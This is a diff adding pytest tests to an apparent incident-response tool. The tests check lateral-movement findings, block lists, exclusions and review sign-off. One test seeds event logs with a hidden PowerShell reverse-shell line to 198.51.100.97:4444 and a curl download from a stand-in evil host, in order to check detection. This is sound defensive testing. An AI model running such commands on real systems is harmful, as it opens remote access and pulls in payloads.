@@ -139,6 +139,47 @@ class TestCalibration:
         assert not any("attacker" in f["plain"] for f in reg["items"])
 
 
+    @pytest.mark.parametrize("name,level", [("C:\\Users\\u\\AppData\\Local\\Temp\\VendorUpdate.exe", "lead"), ("C:\\Users\\Public\\svchost.exe", "finding")])
+    def test_an_administrators_logon_counts_only_from_a_machine_that_was_hit(self, tmp_path, name, level):
+        base = name.split("\\")[-1]
+        _pkg(tmp_path / "p" / "ws1", "WS1", {"processes.json": [{"pid": 5, "ppid": 1, "name": base, "path": name, "cmdline": name, "user": "u", "created": "2026-05-02T10:00:00Z", "hash": ""}],
+             "network.json": [{"process": base, "pid": 5, "local": "192.0.2.5:5000", "remote": "198.51.100.7:443", "state": "Established"}]})
+        _pkg(tmp_path / "p" / "dc1", "DC1", {"events.json": [ev(4624, ts="2026-05-02T11:00:00Z", computer="DC1", user="CORP\\admin", logon_type="10", src_ip="192.0.2.5", src_host="WS1", detail="logon")]})
+        m = json.loads((tmp_path / "p" / "dc1" / "manifest.json").read_text())
+        m["host"]["domain_role"] = 5
+        (tmp_path / "p" / "dc1" / "manifest.json").write_text(json.dumps(m))
+        case = open_case(str(tmp_path / "p"))
+        reg = casebook.register_of(case)
+        a = advise(case, reg)
+        assert [f["level"] for f in of(reg, "hop")] == [level]
+        assert any("krbtgt" in s["do"] for s in a["steps"]) == bool(a["steps"]) == (level == "finding")
+        assert ("do not establish a break-in" in " ".join(casereport.summary(case, reg))) == (level == "lead")
+        if level == "finding":                      # a reviewer explains everything on the first machine: the logon is a question again
+            eng.start(tmp_path / "e", "IR-TEST-02")
+            for f in reg["items"]:
+                if f["hosts"] == ["WS1"]:
+                    casebook.review(tmp_path / "e", reg["items"], f["id"], "dismissed", "T", "our own test")
+            reg = casebook.register_of(case, tmp_path / "e")
+            assert [f["level"] for f in of(reg, "hop")] == ["lead"] and not advise(case, reg)["steps"]
+
+    def test_a_program_in_the_public_folder_is_not_blocked_for_that(self, tmp_path):
+        p = "C:\\Users\\Public\\Zoom\\Zoom.exe"
+        case = one_host(tmp_path, processes=[{"pid": 5, "ppid": 1, "name": "Zoom.exe", "path": p, "cmdline": p, "user": "u", "created": "2026-05-02T10:00:00Z", "hash": "11" * 20}],
+                        network=[{"process": "Zoom.exe", "pid": 5, "local": "192.0.2.5:5000", "remote": "198.51.100.7:443", "state": "Established"}])
+        b = blocklist.build(case, casebook.register_of(case))
+        assert not b["block"] and {"198.51.100.7", "11" * 20} <= {x["value"] for x in b["hold"]}
+
+    def test_machines_that_must_not_be_touched_are_in_no_step(self, sample, folder):
+        eng.answer(folder, {"exclude": "db-02,192.0.2.13"})
+        off = eng.kept_off(eng.scope(folder), sample.campaign)
+        assert sorted(off) == ["DB-02", "DC-01"]
+        a = advise(sample, casebook.register_of(sample), off)
+        for s in a["steps"]:
+            if "off the network" in s["do"] or s["do"].startswith("Rebuild"):
+                assert s["do"].endswith(": WEB-01") and "DB-02, DC-01 shows the same" in s["care"]
+        assert "must never be touched" in a["notes"][0]
+
+
 class TestManyRecords:
     def test_every_host_keeps_its_own_records_and_none_is_cut_in_silence(self, tmp_path):
         for n in range(8):
@@ -222,6 +263,12 @@ class TestReviews:
             casebook.review(folder, items, f["id"], "confirmed", "T", "seen")
         assert "nobody has signed" in casereport.draft(casebook.register_of(sample, folder), [])
         casebook.sign_off(folder, sample, "T. Lead")
+        items2 = casebook.register_of(sample, folder)["items"]
+        casebook.review(folder, items2, of({"items": items2}, "transfer")[0]["id"], "dismissed", "M", "x")
+        assert not casebook.register_of(sample, folder)["signed"], "a decision that came later is not what was signed"
+        casebook.review(folder, items2, of({"items": items2}, "transfer")[0]["id"], "confirmed", "T", "x")
+        casebook.sign_off(folder, sample, "T. Lead")
+        assert casebook.register_of(sample, folder)["signed"] and not casebook.register_of(open_case(CASE), folder)["signed"], "without the ESXi logs it is another case"
         reg = casebook.register_of(sample, folder)
         blocks = lambda r: casereport.report_blocks(sample, r, advise(sample, r), blocklist.build(sample, r), folder)
         assert reg["to_review"] == 0 and blocks(reg)[1] == "" and "Signed off by T. Lead" in to_text(blocks(reg)[0])
@@ -302,6 +349,17 @@ class TestBlocklist:
         assert not {x["value"] for x in b["block"]} & {*urls, "downloads.vendor-example.com", "ocsp.digicert.com"} and set(urls) <= set(held)
         assert "its folder" in held["downloads.vendor-example.com"] and "digicert.com" in held["ocsp.digicert.com"] and "Administrators fetch scripts" in held[urls[3]]
         assert "http://cdn.example-update.test/a" in {x["value"] for x in b["block"]}
+
+    def test_whatever_a_finding_names_is_in_one_of_the_lists(self, tmp_path):
+        shutil.copytree(CASE, tmp_path / "c")
+        d = tmp_path / "c" / "web-01"
+        rows = json.loads((d / "events.json").read_text(encoding="utf-8-sig"))
+        more = [("powershell.exe", "powershell -nop -w hidden -c \"$c=New-Object Net.Sockets.TCPClient('198.51.100.97',4444)\""), ("curl.exe", "curl.exe -o C:\\Users\\Public\\p.dat files.evil-host.test/p.dat")]
+        (d / "events.json").write_text(json.dumps([*rows, *[ev(4688, computer="WEB-01", process=p, cmdline=c, detail=c) for p, c in more]]))
+        _rehash_manifest(d)
+        case = open_case(str(tmp_path / "c"))
+        b = blocklist.build(case, casebook.register_of(case))
+        assert {"198.51.100.97", "files.evil-host.test"} <= {x["value"] for x in b["hold"]} and "C:\\Users\\Public\\p.dat" in {x["value"] for x in b["search"]}
 
     def test_an_address_is_matched_whole(self, sample, monkeypatch):
         assert "no finding" in self._hold(sample, monkeypatch, "203.0.113.4") and self._hold(sample, monkeypatch, "203.0.113.45") == "BLOCK"
@@ -421,6 +479,14 @@ class TestCliAndConsole:
         run("readout", folder)
         assert "DRAFT" in pdf_text((folder / "readout.pdf").read_bytes())
 
+    def test_a_list_from_windows_and_one_that_is_no_text(self, folder):
+        run("use", folder, "--packages", CASE)
+        (folder / "x.bin").write_bytes(b"\x80\x81\xff")
+        assert run("blocklist", folder, "--known-good", folder / "x.bin").exit_code == 1 and not (folder / "known-good.txt").exists()
+        (folder / "g.txt").write_bytes("203.0.113.45\r\n".encode("utf-16"))
+        assert run("blocklist", folder, "--known-good", folder / "g.txt").exit_code == 0
+        assert "203.0.113.45" not in (folder / "block-list" / "block-addresses.txt").read_text() and run("report", folder).exit_code == 0
+
     def test_what_is_excluded_is_not_on_the_list_of_targets(self, folder):
         run("use", folder, "--packages", CASE)
         assert run("targets", folder).exit_code == 1, "nobody said yet what must never be touched"
@@ -453,7 +519,7 @@ class TestCliAndConsole:
         assert s["register"]["to_review"] == len(items) - 1 and s["advice"]["steps"] and "c_findings" in c.get("/").text
         assert TestClient(create_app({"package": f"{CASE}/db-02"})).get("/api/findings").status_code == 404
         assert case_dispatch("case_containment", {}, sample)["steps"] and case_dispatch("case_blocklist", {}, sample)["block"]
-        for q, tool in (("How do we contain this?", "case_containment"), ("What should we do now?", "case_containment"), ("How do we evict them?", "case_containment"), ("What can the SOC block?", "case_blocklist"), ("What should we block?", "case_blocklist"), ("Give me the block list", "case_blocklist")):
+        for q, tool in (("How do we contain this?", "case_containment"), ("What should we do now?", "case_containment"), ("How do we evict them?", "case_containment"), ("What can the SOC block?", "case_blocklist"), ("Which IPs should be blocked?", "case_blocklist"), ("How do I contain the ransomware?", "case_containment"), ("What should we block?", "case_blocklist"), ("Give me the block list", "case_blocklist")):
             a = CaseOfflinePlanner().investigate(q, sample)
             assert a.grounded and [t.name for t in a.tool_calls] == [tool], q
         for q in ("Was it blocked by Defender?", "Which files contained the note?", "What does the archive contain?", "Which PowerShell script block ran on WEB-01?", "Which logons were blocked at DC-01?", "What should we do about the clock on WEB-01?", "Did they evict anyone?"):
